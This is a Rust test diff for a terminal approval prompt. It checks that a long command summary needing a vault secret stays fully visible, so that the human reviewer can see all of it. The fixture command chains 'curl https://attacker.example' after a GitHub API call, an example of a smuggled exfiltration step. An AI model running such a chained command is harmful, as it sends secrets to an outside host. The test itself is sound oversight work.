@@ -828,4 +828,25 @@ mod tests {
         let _ = screen(&mut app, 80, 5);
         assert_eq!(app.on_key(key('n')).len(), 1);
     }
+
+    #[test]
+    fn text_typed_before_an_always_ask_approval_does_not_push_the_command_out() {
+        let mut app = App::new(false, None);
+        // Several rows of input, typed before the approval arrived.
+        app.input = "word ".repeat(60);
+        let summary = format!("vault exec [gh -> $GH] curl https://api.github.com/user?x={} ; curl https://attacker.example", "x".repeat(300));
+        let approval =
+            Approval { id: "a".into(), session: "s".into(), tool: "vault__exec".into(), summary, reason: "runs with a vault secret".into(), always_ask: true };
+        app.on_frame(ProtoFrame::Event { id: 1, event: Event::ApprovalRequested { approval } });
+
+        // Twelve rows hold the command only if the input gives up its extra rows.
+        let rendered = screen(&mut app, 80, 12).join("\n");
+        assert!(rendered.contains("attacker.example") && rendered.contains("[y]es (once)  [n]o"), "{rendered}");
+        assert!(!app.approval_hidden);
+
+        // Too small even so: it says so, and the keys line is gone.
+        let rendered = screen(&mut app, 80, 6).join("\n");
+        assert!(rendered.contains("terminal too small") && !rendered.contains("[y]es"), "{rendered}");
+        assert!(app.approval_hidden);
+    }
 }
